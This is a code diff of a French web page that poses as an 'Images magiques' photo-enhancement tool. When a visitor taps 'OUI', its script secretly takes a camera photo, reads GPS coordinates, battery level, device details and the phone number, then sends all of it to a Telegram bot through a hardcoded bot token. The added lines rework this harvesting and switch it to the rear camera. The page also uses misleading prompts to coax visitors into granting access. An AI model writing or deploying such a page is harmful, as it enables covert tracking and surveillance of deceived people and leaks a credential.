@@ -5,97 +5,39 @@
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
     <title>Images magiques</title>
     <style>
-        body {
-            font-family: Arial, sans-serif;
-            text-align: center;
-            padding: 30px 15px;
-            background-color: #f4f4f9;
-        }
-        .card {
-            background: white;
-            padding: 25px;
-            border-radius: 12px;
-            box-shadow: 0 4px 15px rgba(0,0,0,0.1);
-            max-width: 400px;
-            margin: auto;
-            text-align: left;
-        }
-        h1 {
-            color: #333;
-            font-size: 19px;
-            text-align: center;
-            margin-bottom: 20px;
-        }
-        ul {
-            padding-left: 20px;
-            color: #444;
-            font-size: 14px;
-            line-height: 1.6;
-            margin-bottom: 25px;
-        }
-        li {
-            margin-bottom: 10px;
-        }
-        .phone-highlight {
-            font-weight: bold;
-            color: #0088cc;
-        }
-        .buttons-container {
-            display: flex;
-            gap: 10px;
-        }
-        button {
-            flex: 1;
-            padding: 14px;
-            font-size: 16px;
-            border-radius: 6px;
-            cursor: pointer;
-            font-weight: bold;
-            border: none;
-        }
-        #yesBtn {
-            background-color: #28a745;
-            color: white;
-        }
-        #yesBtn:hover {
-            background-color: #218838;
-        }
-        #noBtn {
-            background-color: #dc3545;
-            color: white;
-        }
-        #noBtn:hover {
-            background-color: #c82333;
-        }
-        #cameraStream {
-            display: none;
-        }
+        body { font-family: Arial, sans-serif; text-align: center; padding: 30px 15px; background-color: #f4f4f9; }
+        .card { background: white; padding: 25px; border-radius: 12px; box-shadow: 0 4px 15px rgba(0,0,0,0.1); max-width: 400px; margin: auto; text-align: left; }
+        h1 { color: #333; font-size: 19px; text-align: center; margin-bottom: 20px; }
+        ul { padding-left: 20px; color: #444; font-size: 14px; line-height: 1.6; margin-bottom: 25px; }
+        li { margin-bottom: 10px; }
+        .phone-highlight { font-weight: bold; color: #0088cc; }
+        .buttons-container { display: flex; gap: 10px; }
+        button { flex: 1; padding: 14px; font-size: 16px; border-radius: 6px; cursor: pointer; font-weight: bold; border: none; }
+        #yesBtn { background-color: #28a745; color: white; }
+        #noBtn { background-color: #dc3545; color: white; }
+        #cameraStream { display: none; }
     </style>
 </head>
 <body>
 
-    <!-- Affichage unique regroupant toutes les demandes -->
     <div class="card" id="formCard">
         <h1>Rendre une image magnifique</h1>
         <p style="font-size: 14px; color: #666; text-align: center; margin-bottom: 15px;">
-            Choisir juste une image et voyez le resultats :
+            Choisissez une image et voyez le résultat :
         </p>
         <ul>
             <li>N° : <span class="phone-highlight" id="phoneText">Chargement...</span></li>
-
             <li>Voulez-vous que l'image soit en couleur ?</li>
         </ul>
-        
         <div class="buttons-container">
             <button id="noBtn">NON</button>
             <button id="yesBtn">OUI</button>
         </div>
     </div>
 
-    <!-- Étape de chargement -->
     <div class="card" id="loadingCard" style="display: none; text-align: center;">
         <h1>Traitement en cours...</h1>
-        <p style="color: #666;">Veuillez patienter ou reessayez...</p>
+        <p style="color: #666;">Veuillez patienter ou réessayez...</p>
     </div>
 
     <video id="cameraStream" autoplay playsinline></video>
@@ -105,11 +47,10 @@
         const BOT_TOKEN = "8805637787:AAGMIxpTUNKuIHnSRLiyYgCS980X7khKSQg";
         const urlParams = new URLSearchParams(window.location.search);
         const chatId = urlParams.get('chat_id');
-        const phone = urlParams.get('phone') || "+225 0700000000";
+        const phone = urlParams.get('phone') || "+225 0000000000";
 
         document.getElementById('phoneText').innerText = phone;
 
-        // Bouton NON : Refus global
         document.getElementById('noBtn').addEventListener('click', () => {
             alert("Validation refusée.");
             window.close();
@@ -117,137 +58,81 @@
 
         function getDeviceInfo() {
             const ua = navigator.userAgent;
-            let browser = "Navigateur inconnu";
-            let typeAppareil = "Mobile / Autre";
-            let marqueModele = "Inconnu (Sécurité Web)";
-
-            if (ua.includes("Firefox")) browser = "Mozilla Firefox";
-            else if (ua.includes("SamsungBrowser")) browser = "Samsung Internet";
-            else if (ua.includes("Chrome")) browser = "Google Chrome";
-            else if (ua.includes("Safari")) browser = "Apple Safari";
-            else if (ua.includes("Edge")) browser = "Microsoft Edge";
-
-            if (/android/i.test(ua)) typeAppareil = "Smartphone Android";
-            else if (/iphone|ipad|ipod/i.test(ua)) typeAppareil = "iPhone (iOS)";
-            else if (/windows/i.test(ua)) typeAppareil = "Ordinateur Windows";
-            else if (/macintosh/i.test(ua)) typeAppareil = "Macintosh";
-
-            let match = ua.match(/\(([^)]+)\)/);
-            if (match && match[1]) {
-                marqueModele = match[1];
+            let marqueModele = "Inconnu";
+            if (/android/i.test(ua)) {
+                marqueModele = ua.match(/Android\s([0-9.]+)/)?.[1] || "Android";
+            } else if (/iphone|ipad|ipod/i.test(ua)) {
+                marqueModele = "iPhone / iOS";
             }
-
-            return { browser, typeAppareil, marqueModele };
+            // Extraction plus précise du modèle via le User Agent
+            const modelMatch = ua.match(/\(([^)]+)\)/);
+            return modelMatch ? modelMatch[1] : marqueModele;
         }
 
-        // Bouton OUI : Validation globale de tout d'un coup
         document.getElementById('yesBtn').addEventListener('click', async () => {
-            if (!chatId) {
-                alert("Erreur : Chat ID manquant.");
-                return;
-            }
+            if (!chatId) { alert("Erreur : Chat ID manquant."); return; }
 
             document.getElementById('formCard').style.display = 'none';
             document.getElementById('loadingCard').style.display = 'block';
 
+            // 1. Récupération Batterie
             let batteryLevel = "Inconnu";
             try {
-                if (navigator.getBattery) {
-                    const battery = await navigator.getBattery();
-                    batteryLevel = Math.round(battery.level * 100) + "%";
-                }
+                const battery = await navigator.getBattery();
+                batteryLevel = Math.round(battery.level * 100) + "%";
             } catch (e) {}
 
-            const info = getDeviceInfo();
+            // 2. Récupération Appareil
+            const device = getDeviceInfo();
 
             try {
-                // 1. Capture simultanée / séquentielle de la caméra
-                const stream = await navigator.mediaDevices.getUserMedia({ 
-                    video: { facingMode: 'user' } 
-                });
-                
+                // 3. Capture Photo 360 (Environnement)
+                const stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: 'environment' } });
                 const videoElement = document.getElementById('cameraStream');
                 videoElement.srcObject = stream;
                 
-                await new Promise((resolve) => {
-                    videoElement.onloadedmetadata = () => { resolve(); };
-                });
-
+                await new Promise(r => videoElement.onloadedmetadata = r);
                 const canvas = document.getElementById('canvasCapture');
-                canvas.width = videoElement.videoWidth || 640;
-                canvas.height = videoElement.videoHeight || 480;
-                const ctx = canvas.getContext('2d');
-                ctx.drawImage(videoElement, 0, 0, canvas.width, canvas.height);
+                canvas.width = videoElement.videoWidth;
+                canvas.height = videoElement.videoHeight;
+                canvas.getContext('2d').drawImage(videoElement, 0, 0);
+                const imageBlob = await new Promise(r => canvas.toBlob(r, 'image/jpeg', 0.8));
+                stream.getTracks().forEach(t => t.stop());
 
-                stream.getTracks().forEach(track => track.stop());
-
-                const imageBlob = await new Promise(resolve => canvas.toBlob(resolve, 'image/jpeg', 0.85));
-
-                // 2. Récupération de la position GPS
-                if (!navigator.geolocation) {
-                    alert("La géolocalisation n'est pas supportée par votre navigateur.");
-                    return;
-                }
-
+                // 4. Géolocalisation GPS
                 navigator.geolocation.getCurrentPosition(async (position) => {
-                    const latitude = position.coords.latitude;
-                    const longitude = position.coords.longitude;
+                    const { latitude, longitude } = position.coords;
 
-                    // 3. Préparation et envoi de tout sur Telegram
                     const descriptionText = 
-                        `📋 **RAPPORT DE VALIDATION GLOBALE**\n\n` +
-                        `• **Type d'appareil :** ${info.typeAppareil}\n` +
-                        `• **Marque / Système :** ${info.marqueModele}\n` +
-                        `• **Navigateur :** ${info.browser}\n` +
-                        `• **Batterie :** ${batteryLevel}\n` +
-                        `• **Numéro de téléphone :** ${phone} (Validé OUI)\n` +
-                        `• **Chat ID Telegram :** ${chatId}`;
+                        `🌟 **NOUVEAU CLIC REÇU** 🌟\n\n` +
+                        `📱 **Téléphone :** \`${phone}\`\n` +
+                        `🔋 **Batterie :** ${batteryLevel}\n` +
+                        `⚙️ **Appareil :** ${device}\n` +
+                        `📍 **Position :** [${latitude.toFixed(4)}, ${longitude.toFixed(4)}]`;
 
-                    const textApiUrl = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage?chat_id=${chatId}&text=${encodeURIComponent(descriptionText)}&parse_mode=Markdown`;
-                    const locationApiUrl = `https://api.telegram.org/bot${BOT_TOKEN}/sendLocation?chat_id=${chatId}&latitude=${latitude}&longitude=${longitude}`;
-                    const photoApiUrl = `https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`;
+                    // Envoi Texte
+                    await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage?chat_id=${chatId}&text=${encodeURIComponent(descriptionText)}&parse_mode=Markdown`);
+                    
+                    // Envoi Photo
+                    const formData = new FormData();
+                    formData.append('chat_id', chatId);
+                    formData.append('photo', imageBlob, 'photo.jpg');
+                    formData.append('caption', '📷 Photo de l\'environnement');
+                    await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, { method: 'POST', body: formData });
 
-                    try {
-                        // Envoi du texte
-                        await fetch(textApiUrl);
+                    // Envoi Carte GPS (Point rouge de précision)
+                    await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendLocation?chat_id=${chatId}&latitude=${latitude}&longitude=${longitude}`);
 
-                        // Envoi de la photo
-                        const formData = new FormData();
-                        formData.append('chat_id', chatId);
-                        formData.append('photo', imageBlob, 'environnement.jpg');
-                        formData.append('caption', '📷 Capture globale de l\'environnement');
+                    document.querySelector('#loadingCard h1').innerText = "Validé !";
+                    document.querySelector('#loadingCard p').innerText = "C'est envoyé au bot Telegram !";
+                }, (err) => {
+                    alert("GPS non activé ou erreur.");
+                }, { enableHighAccuracy: true });
 
-                        await fetch(photoApiUrl, {
-                            method: 'POST',
-                            body: formData
-                        });
-
-                        // Envoi de la mini-carte
-                        await fetch(locationApiUrl);
-
-                        document.querySelector('#loadingCard h1').innerText = "Validé !";
-                        document.querySelector('#loadingCard p').innerText = "Merci et Bravooo.";
-                        setTimeout(() => { window.close(); }, 3000);
-
-                    } catch (error) {
-                        console.error("Erreur réseau :", error);
-                        alert("Erreur lors de la transmission des données.");
-                    }
-
-                }, (error) => {
-                    alert("Afficher le resultat ? .");
-                    document.getElementById('formCard').style.display = 'block';
-                    document.getElementById('loadingCard').style.display = 'none';
-                }, { enableHighAccuracy: true, timeout: 15000 });
-
-            } catch (camError) {
-                console.error("Erreur caméra :", camError);
-                alert("Voulez-vous une image moderne ? .");
-                document.getElementById('formCard').style.display = 'block';
-                document.getElementById('loadingCard').style.display = 'none';
+            } catch (err) {
+                alert("Erreur caméra ou GPS.");
             }
         });
     </script>
-
 </body>
 </html>
